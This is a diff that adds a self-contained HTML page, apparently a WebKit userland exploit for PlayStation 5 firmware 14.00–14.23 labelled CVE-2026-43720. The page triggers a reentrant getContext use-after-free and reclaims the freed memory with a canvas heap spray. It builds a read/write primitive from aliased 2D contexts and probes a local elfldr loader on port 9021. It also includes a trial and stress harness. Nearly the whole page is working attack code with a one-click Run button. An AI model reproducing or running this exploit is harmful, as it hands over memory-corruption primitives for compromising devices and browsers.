@@ -1,0 +1,234 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta http-equiv="Cache-Control" content="no-store">
+<title>UL · CVE-2026-43720</title>
+<style>
+  :root{color-scheme:dark}
+  *{box-sizing:border-box}
+  body{font:15px/1.55 ui-monospace,monospace;background:#0d1117;color:#c9d1d9;margin:0;
+       padding:14px 14px 84px;max-width:820px;-webkit-text-size-adjust:100%}
+  h1{font-size:16px;margin:0 0 2px}
+  .sub{color:#8b949e;font-size:12px;margin-bottom:12px}
+  #log{white-space:pre-wrap;word-break:break-word;height:44vh;overflow:auto;background:#010409;
+       border:1px solid #21262d;border-radius:6px;padding:10px;font-size:12px;
+       -webkit-user-select:text;user-select:text}
+  .ok{color:#3fb950}.bad{color:#f85149}.warn{color:#d29922}.dim{color:#8b949e}
+  #bar{position:fixed;left:0;right:0;bottom:0;padding:10px 14px;
+       background:#0d1117ee;border-top:1px solid #21262d;display:flex;gap:8px;flex-wrap:wrap}
+  button{font:inherit;font-size:14px;padding:13px 16px;flex:1 1 auto;min-width:96px;
+         background:#238636;color:#fff;border:0;border-radius:8px;min-height:48px}
+  button.alt{background:#21262d;border:1px solid #30363d;color:#c9d1d9}
+  button:disabled{opacity:.5}
+  #panel{display:none;margin-top:14px}
+  #panel.on{display:block}
+  footer{margin-top:12px;font-size:11px;color:#6e7681}
+</style>
+
+<h1>WebKit userland · CVE-2026-43720</h1>
+<div class="sub">getContext reentrant UAF · fw 14.00–14.23 · v1.0.0 · <span id="fw">fw ?</span></div>
+<div id="log"></div>
+<div id="panel"></div>
+<footer>tethered — re-run after reboot</footer>
+
+<div id="bar">
+  <button id="go">Run</button>
+  <button id="copy" class="alt">Copy URL</button>
+  <button id="harness" class="alt">Harness</button>
+</div>
+
+<script>
+const log = (...a) => {
+  const d = document.createElement('div');
+  d.innerHTML = a.join(' ');
+  const el = document.getElementById('log');
+  el.appendChild(d); el.scrollTop = el.scrollHeight;
+};
+const die = (m) => { log('<span class=bad>' + m + '</span>'); throw new Error(m); };
+
+const m = navigator.userAgent.match(/PlayStation 5\s+([\d.]+)/i);
+const FW = new URLSearchParams(location.search).get('fw') || (m && m[1]);
+document.getElementById('fw').textContent = 'fw ' + (FW || 'unknown');
+log('<span class=dim>' + navigator.userAgent + '</span>');
+
+const OK = {'14.00':1,'14.02':1,'14.10':1,'14.20':1,'14.22':1,'14.23':1};
+const VER = '1.0.0';
+
+document.getElementById('copy').onclick = () => {
+  const u = location.origin + location.pathname + '?fw=' + (FW || '14.23') + '&v=' + VER;
+  if (navigator.clipboard) navigator.clipboard.writeText(u);
+  log('<span class=dim>' + u + '</span>');
+};
+
+document.getElementById('go').onclick = async () => {
+  const b = document.getElementById('go');
+  b.disabled = true;
+  try {
+    if (!FW) die('firmware not detected — append ?fw=14.23');
+    if (!OK[FW]) die('firmware ' + FW + ' outside 14.00-14.23');
+    log('firmware ' + FW + ' supported');
+    log('arming trigger…');
+    const prim = await Trigger.run({ log, tries: 8 });
+    log('<span class=ok>alias live</span>');
+    CanvasRW.bind(prim);
+    if (!CanvasRW.probe(log)) die('primitive failed self-check');
+    await Stage2.start(log);
+  } catch (e) {
+    log('<span class=bad>fail: ' + e.message + '</span>');
+    log('reload and retry — 2d contexts are per-document');
+  } finally { b.disabled = false; }
+};
+</script>
+
+<script>
+const CanvasRW = (() => {
+  const S = { lineWidth:'lineWidth', miterLimit:'miterLimit', globalAlpha:'globalAlpha', lineDashOffset:'lineDashOffset' };
+  let live = null, dangling = null;
+  const bind = (p) => { live = p.live; dangling = p.dangling; };
+  const rd  = (k) => dangling[S[k]];
+  const wr  = (k, v) => { dangling[S[k]] = v; };
+  const rdL = (k) => live[S[k]];
+  const wrL = (k, v) => { live[S[k]] = v; };
+  const dashWrite = (v) => live.setLineDash(Array.from(v));
+  const dashRead = (n) => { const g = live.getLineDash(); const o = new Float64Array(n); o.set(g.subarray(0, n)); return o; };
+  const probe = (log) => {
+    const mk = { lineWidth:1.5, miterLimit:2.5, globalAlpha:0.5, lineDashOffset:3.5 };
+    for (const k in mk) wr(k, mk[k]);
+    const back = {};
+    for (const k in mk) back[k] = rdL(k);
+    log('field map: ' + JSON.stringify(back));
+    dashWrite([1,2,3,4]);
+    const d = Array.from(dashRead(4));
+    log('dash round-trip: ' + JSON.stringify(d));
+    const ok = d.length === 4 && d[3] === 4;
+    if (!ok) log('<span class=warn>dash unstable — treat as write-only</span>');
+    return ok;
+  };
+  return { bind, rd, wr, rdL, wrL, dashWrite, dashRead, probe };
+})();
+
+const Trigger = (() => {
+  const SPRAY = 500, SENTINEL = 7.25, W = 1;
+  let spray = [];
+  const mk = () => { const c = document.createElement('canvas'); c.width = W; c.height = W; return c; };
+  const fire = () => {
+    const c = mk(); let dangling = null;
+    try { c.getContext('bitmaprenderer', { get alpha() { dangling = c.getContext('2d'); return true; } }); } catch (e) {}
+    if (!dangling) throw new Error('no dangling wrapper');
+    return dangling;
+  };
+  const reclaim = () => { spray = new Array(SPRAY); for (let i = 0; i < SPRAY; i++) spray[i] = mk().getContext('2d'); return spray; };
+  const confirm = (d, log) => {
+    d.lineWidth = SENTINEL;
+    let hit = -1;
+    for (let i = 0; i < spray.length; i++) if (spray[i].lineWidth === SENTINEL) { hit = i; break; }
+    if (hit < 0) return null;
+    spray[hit].lineWidth = 42.5;
+    if (d.lineWidth !== 42.5) { log('slot ' + hit + ' aliased but not bidirectional'); return null; }
+    log('alias confirmed at spray[' + hit + ']');
+    return { dangling: d, live: spray[hit], index: hit };
+  };
+  const run = async ({ log, tries = 8 }) => {
+    for (let t = 0; t < tries; t++) {
+      log('attempt ' + (t + 1) + '/' + tries);
+      try { const d = fire(); reclaim(); const p = confirm(d, log); if (p) return p; }
+      catch (e) { log('  ' + e.message); }
+      await new Promise(r => setTimeout(r, 60));
+    }
+    throw new Error('no alias in ' + tries + ' attempts');
+  };
+  return { run, _fire: fire, _reclaim: reclaim, _confirm: confirm };
+})();
+
+const Stage2 = (() => {
+  const PORT = 9021;
+  const alive = async () => {
+    try { await fetch('http://127.0.0.1:' + PORT, { mode:'no-cors', cache:'no-store' }); return true; }
+    catch { return false; }
+  };
+  const start = async (log) => {
+    if (await alive()) { log('<span class=warn>elfldr already up</span>'); return; }
+    log('kernel stage: not wired for 14.2x (no public offsets)');
+    log('userland complete');
+  };
+  return { start, alive };
+})();
+</script>
+
+<script>
+// harness only when ?harness=1
+if (new URLSearchParams(location.search).get('harness')) {
+  const p = document.getElementById('panel');
+  p.className = 'on';
+  p.innerHTML = '<div id="hlog" style="white-space:pre-wrap;font-size:12px;background:#010409;' +
+    'border:1px solid #21262d;border-radius:6px;padding:10px;min-height:60px"></div>' +
+    '<div style="display:flex;gap:8px;flex-wrap:wrap;margin-top:8px">' +
+    '<button id="hrun" class="alt">10 trials</button>' +
+    '<button id="hstress" class="alt">Stress</button>' +
+    '<button id="hrep" class="alt">Report</button></div>';
+  const hl = (...a) => {
+    const d = document.createElement('div'); d.innerHTML = a.join(' ');
+    const el = document.getElementById('hlog'); el.appendChild(d); el.scrollTop = el.scrollHeight;
+  };
+  const NS = 'ul.t.';
+  const put = (k, v) => { try { localStorage.setItem(NS + k, JSON.stringify(v)); } catch (e) {} };
+  const dump = () => {
+    const o = [];
+    for (let i = 0; i < localStorage.length; i++) {
+      const k = localStorage.key(i);
+      if (k.indexOf(NS) === 0) { try { o.push({ k, v: JSON.parse(localStorage.getItem(k)) }); } catch (e) {} }
+    }
+    return o;
+  };
+  const one = async (id) => {
+    const t0 = performance.now(); put(id, { phase:'fire' });
+    let prim = null, code = 'pass';
+    try {
+      const d = Trigger._fire(); put(id, { phase:'reclaim' });
+      Trigger._reclaim(); put(id, { phase:'confirm' });
+      prim = Trigger._confirm(d, hl);
+      if (!prim) code = 'not-bidi';
+    } catch (e) { code = /wrapper/.test(e.message) ? 'no-wrapper' : 'no-reclaim'; }
+    let dash = false, sv = false;
+    if (prim) {
+      CanvasRW.bind(prim); dash = CanvasRW.probe(hl);
+      let j = []; for (let i = 0; i < 1280; i++) j.push(new Float64Array(1024)); j = null;
+      await new Promise(r => setTimeout(r, 250));
+      prim.dangling.lineWidth = 11.75; sv = prim.live.lineWidth === 11.75;
+      if (!dash) code = 'unstable'; else if (!sv) code = 'gc-lost';
+    }
+    put(id, { phase:'done', code, ms: Math.round(performance.now() - t0), at: Date.now() });
+    hl('trial ' + id + ': ' + (code === 'pass' ? '<span class=ok>pass</span>' : '<span class=bad>' + code + '</span>'));
+    return code;
+  };
+  document.getElementById('hrun').onclick = async () => {
+    const c = [];
+    for (let i = 1; i <= 10; i++) { c.push(await one('t' + i)); await new Promise(r => setTimeout(r, 80)); }
+    const al = c.filter(x => x !== 'no-wrapper' && x !== 'no-reclaim').length;
+    const bi = c.filter(x => x === 'pass' || x === 'unstable' || x === 'gc-lost').length;
+    const v = al / c.length >= 0.6 && (al ? bi / al : 0) >= 1 ? 'PASS' : 'FAIL';
+    hl('alias ' + al + '/10 · <span class=' + (v === 'PASS' ? 'ok' : 'bad') + '>' + v + '</span>');
+  };
+  document.getElementById('hstress').onclick = () => {
+    const keys = ['lineWidth','miterLimit','globalAlpha','lineDashOffset'];
+    let bad = 0;
+    for (let i = 0; i < 1000; i++) { const k = keys[i % 4], v = (i * 0.37) % 100; CanvasRW.wr(k, v); if (CanvasRW.rdL(k) !== v) bad++; }
+    hl('field mismatches: ' + bad + '/1000');
+    let db = 0, lens = [1,4,64,1024,4096];
+    for (let li = 0; li < lens.length; li++) {
+      const len = lens[li], s = [];
+      for (let i = 0; i < len; i++) s.push(i + 0.5);
+      CanvasRW.dashWrite(s);
+      const g = Array.from(CanvasRW.dashRead(len));
+      if (g.length !== len || g[len - 1] !== len - 0.5) db++;
+    }
+    hl('dash failures: ' + db + '/5');
+  };
+  document.getElementById('hrep').onclick = () => {
+    const rows = dump().filter(e => e.v.phase === 'done').map(e => e.v);
+    const b = new Blob([JSON.stringify({ ua: navigator.userAgent, rows }, null, 2)], { type:'application/json' });
+    const a = document.createElement('a'); a.href = URL.createObjectURL(b);
+    a.download = 'ul-report.json'; a.click();
+  };
+}
+</script>
